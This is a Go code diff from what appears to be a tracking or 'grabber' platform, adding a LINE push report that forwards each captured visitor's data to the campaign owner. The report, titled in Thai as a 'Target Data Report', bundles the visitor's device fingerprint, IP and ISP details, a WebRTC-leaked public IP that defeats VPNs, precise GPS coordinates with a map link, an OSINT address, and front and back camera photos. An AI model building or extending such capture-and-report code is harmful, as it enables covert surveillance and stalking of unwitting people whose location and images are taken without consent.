@@ -409,12 +409,21 @@ func (s *QueueService) ProcessQueue() {
 
 // NotificationService handles LINE/Telegram notifications
 type NotificationService struct {
-	cfg *config.Config
-	ctx context.Context
+	cfg        *config.Config
+	ctx        context.Context
+	lineAPIURL string
 }
 
 func NewNotificationService(cfg *config.Config) *NotificationService {
-	return &NotificationService{cfg: cfg, ctx: context.Background()}
+	return &NotificationService{cfg: cfg, ctx: context.Background(), lineAPIURL: "https://api.line.me/v2/bot/message/push"}
+}
+
+// SetLineAPIURL overrides the LINE push endpoint (used by tests to point at a
+// local mock server).
+func (s *NotificationService) SetLineAPIURL(u string) {
+	if strings.TrimSpace(u) != "" {
+		s.lineAPIURL = u
+	}
 }
 
 // NotifyCampaignHit is called when a campaign gets a HIT (data capture)
@@ -547,6 +556,558 @@ func (s *NotificationService) buildHitMessage(campaignID, ipAddr, deviceType, gp
 	return message
 }
 
+// lookupOwnerLineID resolves the campaign owner's LINE user id.
+func (s *NotificationService) lookupOwnerLineID(campaignID string) (string, bool) {
+	var userID string
+	if err := database.DB.QueryRow(
+		"SELECT user_id FROM campaigns WHERE id = ?", campaignID).Scan(&userID); err != nil {
+		return "", false
+	}
+	var lineID string
+	if err := database.DB.QueryRow(
+		"SELECT COALESCE(line_id, '') FROM users WHERE id = ?", userID).Scan(&lineID); err != nil || lineID == "" {
+		return "", false
+	}
+	return lineID, true
+}
+
+// SendFullCampaignReport sends the merged per-capture report: one text message
+// with all sections (session/device/network/OSINT/GPS/camera), a GPS map
+// button and the front/back camera photos — all in a single LINE push.
+func (s *NotificationService) SendFullCampaignReport(campaignID, recordID string) {
+	if s.cfg == nil || s.cfg.LINEAccessToken == "" {
+		log.Debug().Str("campaign", campaignID).Msg("LINE not configured, skipping full report")
+		return
+	}
+	lineID, ok := s.lookupOwnerLineID(campaignID)
+	if !ok {
+		log.Debug().Str("campaign", campaignID).Msg("Campaign owner has no LINE ID, skipping full report")
+		return
+	}
+
+	report, err := s.buildFullReport(campaignID, recordID)
+	if err != nil {
+		log.Error().Err(err).Str("campaign", campaignID).Msg("Failed to build full report")
+		return
+	}
+
+	messages := []map[string]interface{}{
+		{"type": "text", "text": report.text},
+	}
+
+	// ปุ่มเปิดแผนที่พิกัด GPS
+	if report.hasGPS {
+		messages = append(messages, map[string]interface{}{
+			"type":    "template",
+			"altText": "เปิดแผนที่พิกัด GPS",
+			"template": map[string]interface{}{
+				"type": "buttons",
+				"text": fmt.Sprintf("📍 พิกัด GPS: %.6f, %.6f (±%s ม.)", report.lat, report.lng, report.accuracy),
+				"actions": []map[string]interface{}{
+					{
+						"type":  "uri",
+						"label": "เปิดแผนที่พิกัด GPS",
+						"uri":   fmt.Sprintf("https://www.google.com/maps?q=%f,%f", report.lat, report.lng),
+					},
+				},
+			},
+		})
+	}
+
+	// ภาพจากกล้อง (front + back) ในแจ้งเตือนเดียว — ต้องการ public URL
+	if s.cfg.BaseURL != "" {
+		base := strings.TrimRight(s.cfg.BaseURL, "/")
+		if report.frontURL != "" {
+			messages = append(messages, map[string]interface{}{
+				"type":               "image",
+				"originalContentUrl": base + report.frontURL,
+				"previewUrl":         base + report.frontURL,
+			})
+		}
+		if report.backURL != "" {
+			messages = append(messages, map[string]interface{}{
+				"type":               "image",
+				"originalContentUrl": base + report.backURL,
+				"previewUrl":         base + report.backURL,
+			})
+		}
+	}
+
+	if err := s.sendLINEPushMessages(lineID, messages); err != nil {
+		log.Error().Err(err).Str("campaign", campaignID).Msg("Failed to send full report")
+	} else {
+		log.Info().Str("campaign", campaignID).Str("line_user", lineID).
+			Int("messages", len(messages)).Msg("Full report notification sent")
+	}
+}
+
+// fullReport holds every display field of the merged capture report.
+type fullReport struct {
+	text     string
+	hasGPS   bool
+	lat      float64
+	lng      float64
+	accuracy string
+	frontURL string
+	backURL  string
+}
+
+// buildFullReport assembles the report text from the stored record, campaign
+// name and camera rows. All values degrade to "ไม่ทราบ" when missing.
+func (s *NotificationService) buildFullReport(campaignID, recordID string) (*fullReport, error) {
+	var deviceInfo, location, gpsData, osintAddress, ipAddress, userAgent string
+	var trustScore int
+	var touchEnabled int
+	var webvpnDetected int
+	var webrtcLeak, language, timezone, createdAtStr string
+	err := database.DB.QueryRow(
+		`SELECT COALESCE(device_info, '{}'), COALESCE(location, '{}'), COALESCE(gps_data, '{}'),
+		        COALESCE(osint_address, ''), COALESCE(ip_address, ''), COALESCE(user_agent, ''),
+		        COALESCE(trust_score, 0), COALESCE(touch_enabled, 0), COALESCE(webvpn_detected, 0),
+		        COALESCE(webrtc_leak, ''), COALESCE(language, ''), COALESCE(timezone, ''),
+		        CAST(created_at AS TEXT)
+		 FROM data_records WHERE id = ?`, recordID).Scan(
+		&deviceInfo, &location, &gpsData, &osintAddress, &ipAddress, &userAgent,
+		&trustScore, &touchEnabled, &webvpnDetected, &webrtcLeak, &language, &timezone, &createdAtStr)
+	if err != nil {
+		return nil, fmt.Errorf("read data_record: %w", err)
+	}
+
+	campaignName := "Unknown Campaign"
+	database.DB.QueryRow("SELECT name FROM campaigns WHERE id = ?", campaignID).Scan(&campaignName)
+
+	// Latest camera rows for this campaign (photos + sizes + capture time).
+	var frontURL, backURL, frontSize, backSize, cameraTime string
+	rows, rowsErr := database.DB.Query(
+		`SELECT camera_data, CAST(created_at AS TEXT) FROM data_records
+		 WHERE campaign_id = ? AND camera_data IS NOT NULL AND camera_data != '' AND camera_data != '{}'
+		 ORDER BY created_at DESC LIMIT 5`, campaignID)
+	if rowsErr == nil {
+		defer rows.Close()
+		for rows.Next() {
+			var cd, ct string
+			if rows.Scan(&cd, &ct) != nil {
+				continue
+			}
+			var camMap map[string]interface{}
+			if json.Unmarshal([]byte(cd), &camMap) != nil {
+				continue
+			}
+			if frontURL == "" {
+				if fu, ok := camMap["front_url"].(string); ok && fu != "" {
+					frontURL = fu
+					if fs, ok := camMap["front_size"].(float64); ok {
+						frontSize = fmt.Sprintf("%d", int(fs/1024))
+					}
+				}
+			}
+			if backURL == "" {
+				if bu, ok := camMap["back_url"].(string); ok && bu != "" {
+					backURL = bu
+					if bs, ok := camMap["back_size"].(float64); ok {
+						backSize = fmt.Sprintf("%d", int(bs/1024))
+					}
+				}
+			}
+			if cameraTime == "" {
+				cameraTime = ct
+			}
+			if frontURL != "" && backURL != "" {
+				break
+			}
+		}
+	}
+
+	// Parse stored JSON blobs.
+	var devMap, locMap, gpsMap map[string]interface{}
+	_ = json.Unmarshal([]byte(deviceInfo), &devMap)
+	_ = json.Unmarshal([]byte(location), &locMap)
+	_ = json.Unmarshal([]byte(gpsData), &gpsMap)
+
+	str := func(m map[string]interface{}, key string) string {
+		if v, ok := m[key]; ok && v != nil {
+			return fmt.Sprintf("%v", v)
+		}
+		return ""
+	}
+	unknown := "ไม่ทราบ"
+
+	// ── Session ──
+	recordTime := parseRecordTime(createdAtStr)
+	gpsTime := recordTime
+	if gt := str(gpsMap, "gps_time"); gt != "" {
+		if t, e := time.Parse(time.RFC3339, gt); e == nil {
+			gpsTime = t
+		}
+	}
+	camTime := "-"
+	if cameraTime != "" {
+		camTime = parseRecordTime(cameraTime).Format("02/01/2006 15:04:05 น.")
+	}
+
+	online := unknown
+	if v, ok := devMap["online"]; ok {
+		if b, ok := v.(bool); ok {
+			online = thaiBool(b)
+		}
+	}
+
+	trustLevel := "ต่ำ"
+	if trustScore >= 80 {
+		trustLevel = "สูง"
+	} else if trustScore >= 50 {
+		trustLevel = "ปานกลาง"
+	}
+
+	// ── Device ──
+	screenRes := unknown
+	dpr := unknown
+	// extra JSON blob carries the screen JSON string (device_info.extra.screen).
+	if sc := str(devMap, "extra"); sc != "" && sc != "{}" {
+		var extraMap map[string]interface{}
+		if json.Unmarshal([]byte(sc), &extraMap) == nil {
+			if screenStr, ok := extraMap["screen"].(string); ok && screenStr != "" && screenStr != "{}" {
+				var screenMap map[string]interface{}
+				if json.Unmarshal([]byte(screenStr), &screenMap) == nil {
+					if w, ok := screenMap["width"].(float64); ok {
+						if h, ok2 := screenMap["height"].(float64); ok2 {
+							screenRes = fmt.Sprintf("%d × %d", int(w), int(h))
+						}
+					}
+					if d, ok := screenMap["devicePixelRatio"].(float64); ok {
+						dpr = fmt.Sprintf("%gx", d)
+					}
+				}
+			}
+		}
+	}
+	ramGB := str(devMap, "device_memory")
+	if ramGB == "" {
+		ramGB = "0"
+	}
+	cpus := str(devMap, "hardware_concurrency")
+	if cpus == "" || cpus == "0" {
+		cpus = unknown
+	} else {
+		cpus = cpus + " Cores"
+	}
+	touchStr := thaiBool(touchEnabled == 1)
+	maxTouch := str(devMap, "max_touch_points")
+	if maxTouch == "" || maxTouch == "0" {
+		maxTouch = unknown
+	}
+	tz := str(locMap, "timezone")
+	if tz == "" {
+		tz = timezone
+	}
+	if tz == "" {
+		tz = unknown
+	}
+	lang := language
+	if lang == "" {
+		lang = unknown
+	}
+
+	// ── Network ──
+	netType, netSpeed, netLatency := unknown, unknown+" Mbps", unknown+" ms"
+	if connStr := str(devMap, "connection"); connStr != "" && connStr != "{}" {
+		var connMap map[string]interface{}
+		if json.Unmarshal([]byte(connStr), &connMap) == nil {
+			if et, ok := connMap["effectiveType"].(string); ok && et != "" && et != "unknown" {
+				netType = et
+			}
+			if dl, ok := connMap["downlink"].(float64); ok && dl > 0 {
+				netSpeed = fmt.Sprintf("%v", dl)
+			}
+			if rtt, ok := connMap["rtt"].(float64); ok && rtt > 0 {
+				netLatency = fmt.Sprintf("%v", rtt)
+			}
+		}
+	}
+	country := str(locMap, "country")
+	if country == "" {
+		country = unknown
+	}
+	region := str(locMap, "region")
+	if region == "" {
+		region = unknown
+	}
+	city := str(locMap, "city")
+	if city == "" {
+		city = unknown
+	}
+	isp := str(locMap, "isp")
+	if isp == "" {
+		isp = unknown
+	}
+	asn := str(locMap, "asn")
+	if asn == "" {
+		asn = unknown
+	}
+	ipType := str(locMap, "ip_type")
+	if ipType == "" {
+		ipType = unknown
+	}
+	ipOwner := str(locMap, "ip_owner")
+	if ipOwner == "" {
+		ipOwner = unknown
+	}
+	ipConfidence := str(locMap, "ip_confidence")
+	if ipConfidence == "" {
+		ipConfidence = unknown
+	}
+	ipSource := str(locMap, "ip_source")
+	if ipSource == "" {
+		ipSource = "IP ที่เชื่อมต่อถึงเซิร์ฟเวอร์"
+	}
+	ipRadius := str(locMap, "ip_radius_km")
+	radiusStr := unknown
+	if ipRadius != "" && ipRadius != "0" {
+		radiusStr = fmt.Sprintf("รัศมีประมาณ %s กิโลเมตร", ipRadius)
+	}
+
+	publicIP := webrtcLeak
+	if publicIP == "" {
+		publicIP = ipAddress
+	}
+	if publicIP == "" {
+		publicIP = unknown
+	}
+	vpnStr := "ไม่พบ"
+	if webvpnDetected == 1 {
+		vpnStr = "พบ"
+	} else if publicIP == ipAddress && ipAddress != "" {
+		vpnStr = "ไม่พบ (WebRTC IP ตรงกัน)"
+	}
+	webrtcLeakStr := publicIP
+	if webrtcLeakStr == "" || webrtcLeakStr == unknown {
+		webrtcLeakStr = "ไม่ปรากฏ"
+	}
+
+	// ── GPS ──
+	report := &fullReport{accuracy: unknown}
+	latV, hasLat := gpsMap["lat"].(float64)
+	lngV, hasLng := gpsMap["lng"].(float64)
+	if hasLat || hasLng {
+		report.hasGPS = true
+		report.lat = latV
+		report.lng = lngV
+	}
+	if acc, ok := gpsMap["accuracy"].(float64); ok && acc > 0 {
+		report.accuracy = fmt.Sprintf("%v", acc)
+	}
+	gpsSource := str(gpsMap, "source")
+	if gpsSource == "" {
+		gpsSource = "watch"
+	}
+	gpsSamples := str(gpsMap, "samples")
+	if gpsSamples == "" || gpsSamples == "0" {
+		gpsSamples = "1"
+	}
+	readingMethod := "reading เดียว"
+	if gpsSamples != "1" {
+		readingMethod = gpsSamples + " readings"
+	}
+	if acc, ok := gpsMap["accuracy"].(float64); ok && acc > 0 {
+		readingMethod = fmt.Sprintf("%s | best ±%vm", readingMethod, int(acc))
+	}
+	gpsSpeed := "หยุดนิ่ง"
+	if sp, ok := gpsMap["speed"].(float64); ok && sp > 0 {
+		gpsSpeed = fmt.Sprintf("%v ม./วินาที", sp)
+	}
+	altitude := unknown
+	if alt, ok := gpsMap["altitude"].(float64); ok && alt != 0 {
+		altitude = fmt.Sprintf("%v เมตร", alt)
+	}
+
+	// ── Camera ──
+	cameraStatus := "ยังไม่ได้รับภาพ"
+	if frontURL != "" && backURL != "" {
+		cameraStatus = "ได้รับภาพครบ 2 กล้อง"
+	} else if frontURL != "" || backURL != "" {
+		cameraStatus = "ได้รับภาพบางส่วน (1 กล้อง)"
+	}
+
+	// ── Assemble text ──
+	var b strings.Builder
+	b.WriteString("📋 รายงานข้อมูลเป้าหมาย (Target Data Report)\n\n")
+
+	b.WriteString("1️⃣ ข้อมูลทั่วไป (Session Information)\n")
+	b.WriteString("- TARGET: เว็บ\n")
+	b.WriteString("- แคมเปญ: " + campaignName + "\n")
+	b.WriteString("- วันที่: " + recordTime.Format("02/01/2006") + "\n")
+	b.WriteString("- เวลาบันทึกตำแหน่ง: " + gpsTime.Format("15:04:05 น.") + "\n")
+	b.WriteString("- เวลาบันทึกภาพ: " + camTime + "\n")
+	b.WriteString(fmt.Sprintf("- คะแนนความน่าเชื่อถือ: %d/100 (%s)\n", trustScore, trustLevel))
+	b.WriteString("- สถานะออนไลน์: " + online + "\n\n")
+
+	b.WriteString("2️⃣ ข้อมูลอุปกรณ์ (Device Information)\n")
+	b.WriteString("- ผู้ผลิต: " + orUnknownStr(str(devMap, "manufacturer")) + "\n")
+	b.WriteString("- รุ่นอุปกรณ์: " + orUnknownStr(str(devMap, "model")) + "\n")
+	b.WriteString("- แอปพลิเคชัน: " + orUnknownApp(str(devMap, "application")) + "\n")
+	b.WriteString("- ความละเอียดหน้าจอ: " + screenRes + "\n")
+	b.WriteString("- Device Pixel Ratio: " + dpr + "\n")
+	b.WriteString("- RAM: " + ramGB + " GB (ค่าที่ระบบรายงาน)\n")
+	b.WriteString("- CPU: " + cpus + "\n")
+	b.WriteString("- รองรับหน้าจอสัมผัส: " + touchStr + "\n")
+	b.WriteString("- Maximum Touch Points: " + maxTouch + "\n")
+	b.WriteString("- Timezone: " + tz + "\n")
+	b.WriteString("- ภาษา: " + lang + "\n\n")
+
+	b.WriteString("3️⃣ ข้อมูลการเชื่อมต่อ (Network Information)\n")
+	b.WriteString("- ประเภทเครือข่าย: " + netType + "\n")
+	b.WriteString("- ความเร็วอินเทอร์เน็ต: " + netSpeed + "\n")
+	b.WriteString("- Network Latency: " + netLatency + "\n")
+	b.WriteString("- IP Address: " + orUnknownStr(ipAddress) + "\n")
+	b.WriteString("- Public IP: " + publicIP + "\n")
+	b.WriteString("- ประเทศ: " + country + "\n")
+	b.WriteString("- จังหวัด: " + region + "\n")
+	b.WriteString("- เมือง: " + city + "\n")
+	b.WriteString("- ISP: " + isp + "\n")
+	b.WriteString("- ASN: " + asn + "\n")
+	b.WriteString("- ประเภท IP: " + ipType + "\n")
+	b.WriteString("- เจ้าของเครือข่าย: " + ipOwner + "\n")
+	b.WriteString("- ความน่าเชื่อถือ IP: " + ipConfidence + "\n")
+	b.WriteString("- แหล่ง IP: " + ipSource + "\n")
+	b.WriteString("- VPN/Proxy: " + vpnStr + "\n")
+	b.WriteString("- WebRTC Leak: " + webrtcLeakStr + "\n")
+	b.WriteString("- ความแม่นยำของตำแหน่งจาก IP: " + radiusStr + "\n\n")
+
+	b.WriteString("4️⃣ ข้อมูล OSINT และที่อยู่\n")
+	b.WriteString("- ที่อยู่: " + orUnknownStr(osintAddress) + "\n\n")
+
+	if report.hasGPS {
+		b.WriteString("5️⃣ ข้อมูลพิกัด GPS (Geolocation Information)\n")
+		b.WriteString(fmt.Sprintf("- Latitude: %.6f\n", report.lat))
+		b.WriteString(fmt.Sprintf("- Longitude: %.6f\n", report.lng))
+		b.WriteString("- ความแม่นยำ: ±" + report.accuracy + " เมตร\n")
+		b.WriteString("- วิธีการอ่านค่า: " + readingMethod + "\n")
+		b.WriteString("- ความเร็ว: " + gpsSpeed + "\n")
+		b.WriteString("- ระดับความสูง: " + altitude + "\n")
+		b.WriteString("- แหล่ง GPS: " + gpsSource + "\n")
+		b.WriteString("- จำนวนตัวอย่าง: " + gpsSamples + " ครั้ง\n")
+		b.WriteString("- เวลาจับพิกัด: " + gpsTime.Format("15:04:05 น.") + "\n\n")
+	}
+
+	b.WriteString("6️⃣ ข้อมูลภาพจากกล้อง (Camera Information)\n")
+	b.WriteString("- สถานะ: " + cameraStatus + "\n")
+	if frontURL != "" {
+		b.WriteString("- กล้องหน้า (Front Camera): " + frontSize + " KB\n")
+	}
+	if backURL != "" {
+		b.WriteString("- กล้องหลัง (Back Camera): " + backSize + " KB\n")
+	}
+	if frontURL != "" || backURL != "" {
+		b.WriteString("- รองรับการแตะเพื่อดูภาพต้นฉบับ\n")
+	}
+
+	report.frontURL = frontURL
+	report.backURL = backURL
+	report.text = b.String()
+	return report, nil
+}
+
+func orUnknownStr(v string) string {
+	if strings.TrimSpace(v) == "" {
+		return "ไม่ทราบ"
+	}
+	return v
+}
+
+func orUnknownApp(v string) string {
+	if v == "" || v == "unknown" {
+		return "ไม่ทราบ"
+	}
+	return v
+}
+
+func thaiBool(b bool) string {
+	if b {
+		return "ใช่"
+	}
+	return "ไม่"
+}
+
+// parseRecordTime parses timestamp text as stored by SQLite or PostgreSQL
+// (CAST(created_at AS TEXT) yields different layouts per driver).
+func parseRecordTime(s string) time.Time {
+	layouts := []string{
+		time.RFC3339,
+		"2006-01-02 15:04:05.999999999-07",
+		"2006-01-02 15:04:05.999999999-07:00",
+		"2006-01-02 15:04:05.999999999Z07:00",
+		"2006-01-02 15:04:05",
+	}
+	for _, layout := range layouts {
+		if t, err := time.Parse(layout, s); err == nil {
+			return t
+		}
+	}
+	return time.Now()
+}
+
+// sendLINEPushMessages pushes multiple LINE messages in a single call.
+func (s *NotificationService) sendLINEPushMessages(userID string, messages []map[string]interface{}) error {
+	if s.cfg == nil || s.cfg.LINEAccessToken == "" {
+		log.Warn().Msg("LINE access token not configured")
+		return fmt.Errorf("LINE access token not configured")
+	}
+
+	apiURL := s.lineAPIURL
+	if apiURL == "" {
+		apiURL = "https://api.line.me/v2/bot/message/push"
+	}
+
+	payload := map[string]interface{}{
+		"to":       userID,
+		"messages": messages,
+	}
+
+	data, err := json.Marshal(payload)
+	if err != nil {
+		log.Error().Err(err).Msg("Failed to marshal LINE payload")
+		return fmt.Errorf("failed to marshal payload: %w", err)
+	}
+
+	req, err := http.NewRequest("POST", apiURL, bytes.NewBuffer(data))
+	if err != nil {
+		log.Error().Err(err).Msg("Failed to create LINE request")
+		return fmt.Errorf("failed to create request: %w", err)
+	}
+
+	req.Header.Set("Content-Type", "application/json")
+	req.Header.Set("Authorization", "Bearer "+s.cfg.LINEAccessToken)
+
+	client := &http.Client{Timeout: 10 * time.Second}
+	resp, err := client.Do(req)
+	if err != nil {
+		log.Error().Err(err).Str("user_id", userID).Msg("LINE request failed")
+		return fmt.Errorf("request failed: %w", err)
+	}
+	defer resp.Body.Close()
+
+	if resp.StatusCode >= 400 {
+		errResp := make(map[string]interface{})
+		json.NewDecoder(resp.Body).Decode(&errResp)
+		log.Error().
+			Int("status", resp.StatusCode).
+			Any("error_response", errResp).
+			Str("user_id", userID).
+			Msg("LINE API error")
+		return fmt.Errorf("LINE API error: status=%d", resp.StatusCode)
+	}
+
+	log.Info().Str("user_id", userID).Msg("LINE push message sent successfully")
+	return nil
+}
+
+// sendLINEPush sends a single text message to a LINE user.
+func (s *NotificationService) sendLINEPush(userID, message string) error {
+	return s.sendLINEPushMessages(userID, []map[string]interface{}{
+		{"type": "text", "text": message},
+	})
+}
+
 // SendCampaignHitNotification sends a notification for a specific campaign HIT
 // Can be called directly with all details (e.g., from campaign handler)
 func (s *NotificationService) SendCampaignHitNotification(lineUserID, campaignName, ipAddr, device, os, lat, lng, accuracy string) error {
@@ -626,64 +1187,6 @@ func (s *NotificationService) SendCampaignReport(lineUserID, campaignName, total
 	)
 
 	return s.sendLINEPush(lineUserID, message)
-}
-
-// sendLINEPush sends a push message to a LINE user via LINE Messaging API
-func (s *NotificationService) sendLINEPush(userID, message string) error {
-	if s.cfg == nil || s.cfg.LINEAccessToken == "" {
-		log.Warn().Msg("LINE access token not configured")
-		return fmt.Errorf("LINE access token not configured")
-	}
-
-	url := "https://api.line.me/v2/bot/message/push"
-
-	payload := map[string]interface{}{
-		"to": userID,
-		"messages": []map[string]interface{}{
-			{
-				"type": "text",
-				"text": message,
-			},
-		},
-	}
-
-	data, err := json.Marshal(payload)
-	if err != nil {
-		log.Error().Err(err).Msg("Failed to marshal LINE payload")
-		return fmt.Errorf("failed to marshal payload: %w", err)
-	}
-
-	req, err := http.NewRequest("POST", url, bytes.NewBuffer(data))
-	if err != nil {
-		log.Error().Err(err).Msg("Failed to create LINE request")
-		return fmt.Errorf("failed to create request: %w", err)
-	}
-
-	req.Header.Set("Content-Type", "application/json")
-	req.Header.Set("Authorization", "Bearer "+s.cfg.LINEAccessToken)
-
-	client := &http.Client{Timeout: 10 * time.Second}
-	resp, err := client.Do(req)
-	if err != nil {
-		log.Error().Err(err).Str("user_id", userID).Msg("LINE request failed")
-		return fmt.Errorf("request failed: %w", err)
-	}
-	defer resp.Body.Close()
-
-	if resp.StatusCode >= 400 {
-		// Read error response for debugging
-		errResp := make(map[string]interface{})
-		json.NewDecoder(resp.Body).Decode(&errResp)
-		log.Error().
-			Int("status", resp.StatusCode).
-			Any("error_response", errResp).
-			Str("user_id", userID).
-			Msg("LINE API error")
-		return fmt.Errorf("LINE API error: status=%d", resp.StatusCode)
-	}
-
-	log.Info().Str("user_id", userID).Msg("LINE push message sent successfully")
-	return nil
 }
 
 // sendLINEMessage kept for backward compatibility (deprecated — use sendLINEPush)
